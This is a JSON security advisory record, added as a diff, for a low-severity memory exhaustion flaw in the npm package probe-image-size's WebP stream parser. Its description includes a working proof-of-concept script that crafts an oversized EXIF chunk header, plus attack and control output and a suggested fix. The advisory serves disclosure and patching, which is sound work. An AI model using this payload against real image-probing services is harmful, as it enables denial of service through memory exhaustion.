@@ -1,0 +1,65 @@
+{
+  "Severity": "LOW",
+  "UpdatedAt": "2026-12-21T22:55:21Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "probe-image-size"
+  },
+  "Advisory": {
+    "DatabaseId": 561058,
+    "Id": "GSA_kwCzR0hTQS01djh4LXJtN3ctbTRjN84ACI-i",
+    "GhsaId": "GHSA-5v8x-rm7w-m4c7",
+    "References": [
+      {
+        "Url": "https://github.com/nodeca/probe-image-size/security/advisories/GHSA-5v8x-rm7w-m4c7"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-134166"
+      },
+      {
+        "Url": "https://github.com/nodeca/probe-image-size/commit/d91678eaff2aad93f7b05bc5212b75856164ec7a"
+      },
+      {
+        "Url": "https://github.com/nodeca/probe-image-size/blob/64565c3c8b4b69655426cdfce250e6a93455c9da/lib/parse_stream/webp.js#L91-L92"
+      },
+      {
+        "Url": "https://github.com/nodeca/probe-image-size/releases/tag/7.5.0"
+      },
+      {
+        "Url": "https://www.vulncheck.com/advisories/probe-image-size-before-7.5.0-memory-exhaustion-via-webp-exif-chunk-length"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-5v8x-rm7w-m4c7"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-5v8x-rm7w-m4c7"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-134166"
+      }
+    ],
+    "Description": "Found with AploSec and confirmed by execution.\n\n## Summary\nIn the stream and URL paths, a WebP file that declares an EXIF chunk of length 0xFFFFFFF0 makes the parser buffer every byte it receives while waiting for that chunk, and the probe never resolves. In the test, 1,500 MB sent gave 1,564 MB of resident memory.\n\n## Affected versions\n- probe-image-size 7.4.0 (npm latest, published 2026-08-15). Default-branch HEAD 64565c3c (\"7.4.0 released\") is identical to the release, and it is still the latest commit and version as of 2026-10-22.\n\n## Details\n`lib/parse_stream/webp.js:91` (`parseExif`). After the `VP8X` header, the parser reads the `EXIF` chunk with `parser._bytes(length)`, where `length` is the 32-bit size taken from the file. There is no upper bound, so the stream parser accumulates data until that many bytes have arrived. `probe.sync` is not affected because it works on a buffer the caller already holds.\n\nAttacker model: remote and unauthenticated. The attacker controls the image stream, most realistically by serving it from a URL that the target passes to `probe(url)`.\n\n## Proof of concept\n`poc4.js` (`node poc4.js attack 1500` or `node poc4.js control 1`):\n```js\n// unbounded buffering of declared EXIF chunk (webp). arg: attack|control, MB to send\nconst { PassThrough } = require('stream'); const probe = require('probe-image-size')\nconst mode = process.argv[2], MB = +process.argv[3]\nconst u32 = n =\u003e { const b = Buffer.alloc(4); b.writeUInt32LE(n \u003e\u003e\u003e 0); return b }\nconst vp8x = Buffer.concat([Buffer.from('VP8X'), u32(10), Buffer.from([8, 0, 0, 0, 9, 0, 0, 9, 0, 0])]) // 10x10 + EXIF flag\nconst declared = mode === 'attack' ? 0xFFFFFFF0 : 64\nconst head = Buffer.concat([Buffer.from('RIFF'), u32(0xFFFFFFF0), Buffer.from('WEBP'), vp8x, Buffer.from('EXIF'), u32(declared)])\nconst ps = new PassThrough(); let sent = 0, done = false\nprobe(ps).then(r =\u003e { done = true; console.log('RESOLVED', JSON.stringify(r)) }, e =\u003e { done = true; console.log('REJECTED', e.message) })\nps.write(head)\nconst mb = () =\u003e (process.memoryUsage().rss / 1048576).toFixed(0)\nconst t = setInterval(() =\u003e {\n  if (done || sent \u003e= MB) { clearInterval(t); console.log(`${mode}: sent=${sent}MB rss=${mb()}MB resolved=${done}`); process.exit(0) }\n  ps.write(Buffer.alloc(1 \u003c\u003c 20, 0x41)); sent++\n}, 0)\n```\nTest environment: Docker `node:22-slim` (Node 22.23.4), `npm i probe-image-size@7.4.0` (and 7.3.0 in `./old` where noted), runs with `docker run --rm --network none`.\n\nControl: the same stream with a declared EXIF length of 64 resolves at once with the right size, memory flat:\n```\nRESOLVED {\"width\":10,\"height\":10,\"type\":\"webp\",\"mime\":\"image/webp\",\"wUnits\":\"px\",\"hUnits\":\"px\"}\ncontrol: sent=1MB rss=57MB resolved=true\n```\nAttack:\n```\nattack: sent=1500MB rss=1564MB resolved=false\n```\n\n## Impact\nLow. Memory grows one to one with the bytes the attacker actually sends, so there is no amplification. But the probe never resolves or rejects on its own, and the library otherwise reads only a small header, so callers do not expect it to hold hundreds of megabytes. On the URL path the needle read timeout is idle based, so a server that keeps sending is never cut off. The realistic attacker is a malicious HTTP server behind a URL the target is asked to probe (link previews, avatar or image URL fields). Several such connections can exhaust the process's memory.\n\n## Suggested fix\nReject or skip EXIF chunks whose declared size is above a sane maximum (for example 64 KiB, since only the orientation tag is needed) before calling `parser._bytes(length)`.\n\nZachariah Mithani (zachariah@aplosai.com)\nAploSec (aplosec.si)\n\nCredit: Zachariah Mithani (@zachariah-mithani, AploSec)",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-21T22:55:17Z",
+    "Severity": "LOW",
+    "Summary": "probe-image-size WebP stream parser buffers an attacker-declared EXIF chunk without limit",
+    "UpdatedAt": "2026-12-21T22:55:21Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 3.7,
+      "VectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:L"
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "7.5.0"
+      },
+      "VulnerableVersionRange": "\u003c= 7.4.0"
+    }
+  ]
+}
